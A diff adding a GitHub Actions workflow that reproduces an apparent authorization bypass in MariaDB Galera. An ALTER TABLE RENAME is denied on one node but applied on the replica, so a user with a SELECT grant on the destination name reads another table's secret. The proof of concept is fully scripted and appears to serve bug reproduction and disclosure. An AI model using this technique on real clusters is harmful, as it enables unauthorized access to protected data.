@@ -1,0 +1,232 @@
+name: MariaDB Galera TOI RENAME authorization reproduction
+
+on:
+  push:
+    branches:
+      - repro/mariadb-galera-toi-rename
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  two-node-reproduction:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 35
+    steps:
+      - name: Run two-node Galera authorization and data-access PoC
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+
+          IMAGE="quay.io/mariadb-foundation/mariadb-devel:verylatest"
+          ROOT_PASSWORD="GaleraRootRepro_2026!"
+          ATTACKER_PASSWORD="GaleraAttackerRepro_2026!"
+          READER_PASSWORD="GaleraReaderRepro_2026!"
+          NETWORK="mariadb-toi-repro"
+          LOG_DIR="${RUNNER_TEMP}/mariadb-galera-toi-rename"
+          mkdir -p "$LOG_DIR"
+
+          cleanup() {
+            set +e
+            docker logs mariadb-node1 > "$LOG_DIR/node1.log" 2>&1
+            docker logs mariadb-node2 > "$LOG_DIR/node2.log" 2>&1
+            docker rm -f mariadb-node2 mariadb-node1 >/dev/null 2>&1
+            docker network rm "$NETWORK" >/dev/null 2>&1
+          }
+          trap cleanup EXIT
+
+          fail() {
+            echo "REPRO_RESULT=FAIL"
+            echo "FAIL_REASON=$*"
+            exit 1
+          }
+
+          echo "Pulling official MariaDB Foundation development image: $IMAGE"
+          docker pull "$IMAGE"
+
+          VERSION="$(docker run --rm --entrypoint sh "$IMAGE" -lc 'mariadbd --version 2>&1 | head -1')"
+          PROVIDER="$(docker run --rm --entrypoint sh "$IMAGE" -lc 'find /usr/lib /usr/lib64 /usr/local -name libgalera_smm.so -print -quit 2>/dev/null')"
+          echo "SERVER_VERSION=$VERSION"
+          echo "GALERA_PROVIDER=$PROVIDER"
+          [ -n "$PROVIDER" ] || fail "libgalera_smm.so not found in the MariaDB development image"
+
+          docker network create "$NETWORK" >/dev/null
+
+          echo "Starting node 1 (bootstrap)..."
+          docker run -d --name mariadb-node1 --network "$NETWORK" \
+            -e MARIADB_ROOT_PASSWORD="$ROOT_PASSWORD" \
+            "$IMAGE" \
+            --wsrep-on=ON \
+            --wsrep-provider="$PROVIDER" \
+            --wsrep-cluster-name=mariadb-toi-rename-repro \
+            --wsrep-cluster-address=gcomm:// \
+            --wsrep-node-name=node1 \
+            --wsrep-node-address=mariadb-node1 \
+            --wsrep-sst-method=rsync \
+            --binlog-format=ROW \
+            --default-storage-engine=InnoDB \
+            --innodb-autoinc-lock-mode=2 >/dev/null
+
+          root_sql() {
+            local node="$1"
+            local sql="$2"
+            docker exec -e MYSQL_PWD="$ROOT_PASSWORD" "$node" \
+              mariadb --protocol=socket -uroot --batch --raw --skip-column-names -e "$sql"
+          }
+
+          app_sql() {
+            local node="$1"
+            local user="$2"
+            local password="$3"
+            local sql="$4"
+            docker exec -e MYSQL_PWD="$password" "$node" \
+              mariadb --protocol=tcp -h127.0.0.1 -u"$user" --batch --raw --skip-column-names -e "$sql"
+          }
+
+          wait_ready() {
+            local node="$1"
+            for i in $(seq 1 90); do
+              if root_sql "$node" "SELECT 1" >/dev/null 2>&1; then
+                return 0
+              fi
+              sleep 2
+            done
+            docker logs "$node" || true
+            fail "$node did not become SQL-ready"
+          }
+
+          wait_ready mariadb-node1
+          echo "Node 1 SQL-ready; checking Galera status..."
+          root_sql mariadb-node1 "SHOW GLOBAL STATUS LIKE 'wsrep_ready'; SHOW GLOBAL STATUS LIKE 'wsrep_cluster_size';"
+
+          echo "Starting node 2 (joining node 1)..."
+          docker run -d --name mariadb-node2 --network "$NETWORK" \
+            -e MARIADB_ROOT_PASSWORD="$ROOT_PASSWORD" \
+            "$IMAGE" \
+            --wsrep-on=ON \
+            --wsrep-provider="$PROVIDER" \
+            --wsrep-cluster-name=mariadb-toi-rename-repro \
+            --wsrep-cluster-address=gcomm://mariadb-node1 \
+            --wsrep-node-name=node2 \
+            --wsrep-node-address=mariadb-node2 \
+            --wsrep-sst-method=rsync \
+            --binlog-format=ROW \
+            --default-storage-engine=InnoDB \
+            --innodb-autoinc-lock-mode=2 >/dev/null
+
+          wait_ready mariadb-node2
+
+          echo "Waiting for a healthy two-node Primary/Synced cluster..."
+          CLUSTER_OK=0
+          for i in $(seq 1 90); do
+            SIZE="$(root_sql mariadb-node1 "SHOW GLOBAL STATUS LIKE 'wsrep_cluster_size'" | awk 'NR==1 {print $2}')"
+            READY="$(root_sql mariadb-node1 "SHOW GLOBAL STATUS LIKE 'wsrep_ready'" | awk 'NR==1 {print $2}')"
+            STATE="$(root_sql mariadb-node1 "SHOW GLOBAL STATUS LIKE 'wsrep_local_state_comment'" | awk 'NR==1 {print $2}')"
+            if [ "$SIZE" = "2" ] && [ "$READY" = "ON" ] && [ "$STATE" = "Synced" ]; then
+              CLUSTER_OK=1
+              break
+            fi
+            sleep 2
+          done
+          [ "$CLUSTER_OK" = "1" ] || {
+            docker logs mariadb-node1 || true
+            docker logs mariadb-node2 || true
+            fail "Galera did not reach wsrep_cluster_size=2, wsrep_ready=ON, wsrep_local_state_comment=Synced"
+          }
+
+          echo "CLUSTER_STATUS=2 nodes, Primary/Synced"
+          root_sql mariadb-node1 "SELECT VERSION(), @@version_comment; SHOW GLOBAL STATUS LIKE 'wsrep_cluster_size'; SHOW GLOBAL STATUS LIKE 'wsrep_local_state_comment';"
+          root_sql mariadb-node2 "SHOW GLOBAL STATUS LIKE 'wsrep_cluster_size'; SHOW GLOBAL STATUS LIKE 'wsrep_local_state_comment';"
+
+          echo "Creating source table, destination placeholder, attacker and reader grants..."
+          root_sql mariadb-node1 "
+            CREATE DATABASE d1;
+            CREATE TABLE d1.src (
+              id INT PRIMARY KEY,
+              secret VARCHAR(100)
+            ) ENGINE=InnoDB;
+            INSERT INTO d1.src VALUES (1, 'GALERA_RENAME_ACL_SECRET_7f4b9a');
+            CREATE TABLE d1.dst (
+              id INT PRIMARY KEY,
+              placeholder_value INT
+            ) ENGINE=InnoDB;
+            CREATE USER 'attacker'@'%' IDENTIFIED BY '$ATTACKER_PASSWORD';
+            CREATE USER 'reader'@'%' IDENTIFIED BY '$READER_PASSWORD';
+            GRANT ALTER, DROP ON d1.src TO 'attacker'@'%';
+            GRANT SELECT ON d1.dst TO 'reader'@'%';
+            DROP TABLE d1.dst;
+          "
+
+          echo "Verifying grants replicated to node 2 and the placeholder was dropped..."
+          ACL_COUNT="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM mysql.tables_priv WHERE Db='d1' AND Table_name='dst' AND User='reader' AND Table_priv LIKE '%Select%'")"
+          DST_BEFORE="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='dst'")"
+          [ "$ACL_COUNT" = "1" ] || fail "reader destination-name SELECT grant did not survive/replicate (count=$ACL_COUNT)"
+          [ "$DST_BEFORE" = "0" ] || fail "destination placeholder still exists on node 2 (count=$DST_BEFORE)"
+
+          echo "Checking reader cannot access the source or nonexistent destination before attack..."
+          set +e
+          READER_SRC_OUT="$(app_sql mariadb-node2 reader "$READER_PASSWORD" "SELECT secret FROM d1.src" 2>&1)"
+          READER_SRC_RC=$?
+          READER_DST_OUT="$(app_sql mariadb-node2 reader "$READER_PASSWORD" "SELECT secret FROM d1.dst" 2>&1)"
+          READER_DST_RC=$?
+          set -e
+          printf '%s\n' "$READER_SRC_OUT"
+          printf '%s\n' "$READER_DST_OUT"
+          [ "$READER_SRC_RC" -ne 0 ] && echo "$READER_SRC_OUT" | grep -Eq 'ERROR 1142|ERROR 1143' || fail "reader unexpectedly accessed d1.src or failed for an unexpected reason"
+          [ "$READER_DST_RC" -ne 0 ] && echo "$READER_DST_OUT" | grep -q 'ERROR 1146' || fail "d1.dst should be absent before attack"
+
+          echo "Executing the unprivileged ALTER TABLE RENAME on node 1..."
+          set +e
+          ATTACK_OUT="$(app_sql mariadb-node1 attacker "$ATTACKER_PASSWORD" "ALTER TABLE d1.src RENAME TO d1.dst" 2>&1)"
+          ATTACK_RC=$?
+          set -e
+          printf '%s\n' "$ATTACK_OUT"
+          [ "$ATTACK_RC" -ne 0 ] || fail "attacker's ALTER succeeded locally; expected destination INSERT/CREATE denial"
+          echo "$ATTACK_OUT" | grep -q 'ERROR 1142' || fail "attacker failed, but not with ER_TABLEACCESS_DENIED_ERROR (1142)"
+
+          echo "Polling node 2 for a possibly-applied TOI rename..."
+          REMOTE_RENAME=0
+          for i in $(seq 1 90); do
+            DST_COUNT="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='dst'")"
+            SRC_COUNT="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='src'")"
+            if [ "$DST_COUNT" = "1" ] && [ "$SRC_COUNT" = "0" ]; then
+              REMOTE_RENAME=1
+              break
+            fi
+            sleep 2
+          done
+
+          SRC1="$(root_sql mariadb-node1 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='src'")"
+          DST1="$(root_sql mariadb-node1 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='dst'")"
+          SRC2="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='src'")"
+          DST2="$(root_sql mariadb-node2 "SELECT COUNT(*) FROM information_schema.tables WHERE table_schema='d1' AND table_name='dst'")"
+
+          echo "NODE1_src=$SRC1 NODE1_dst=$DST1 NODE2_src=$SRC2 NODE2_dst=$DST2"
+          [ "$SRC1" = "1" ] && [ "$DST1" = "0" ] || fail "node 1 did not retain src without dst after local denial"
+          [ "$REMOTE_RENAME" = "1" ] && [ "$SRC2" = "0" ] && [ "$DST2" = "1" ] || fail "node 2 did not apply the rename after node 1 denied it"
+
+          echo "Checking whether reader's old destination-name grant exposes the source secret..."
+          SECRET="$(app_sql mariadb-node2 reader "$READER_PASSWORD" "SELECT secret FROM d1.dst WHERE id=1")"
+          echo "READER_READBACK=$SECRET"
+          [ "$SECRET" = "GALERA_RENAME_ACL_SECRET_7f4b9a" ] || fail "reader could not retrieve the original source secret via d1.dst"
+
+          echo "REPRO_RESULT=FULL_REPRODUCED"
+          echo "CONFIRMED: node 1 returned ER_TABLEACCESS_DENIED_ERROR and retained src;"
+          echo "CONFIRMED: node 2 renamed src to dst through Galera TOI;"
+          echo "CONFIRMED: reader used the pre-existing d1.dst SELECT grant to read the source secret."
+      - name: Capture node logs
+        if: always()
+        shell: bash
+        run: |
+          mkdir -p "${RUNNER_TEMP}/mariadb-galera-toi-rename"
+          docker logs mariadb-node1 > "${RUNNER_TEMP}/mariadb-galera-toi-rename/node1.log" 2>&1 || true
+          docker logs mariadb-node2 > "${RUNNER_TEMP}/mariadb-galera-toi-rename/node2.log" 2>&1 || true
+      - name: Upload reproduction logs
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: mariadb-galera-toi-rename-reproduction
+          path: ${{ runner.temp }}/mariadb-galera-toi-rename/
+          if-no-files-found: warn
+          retention-days: 14
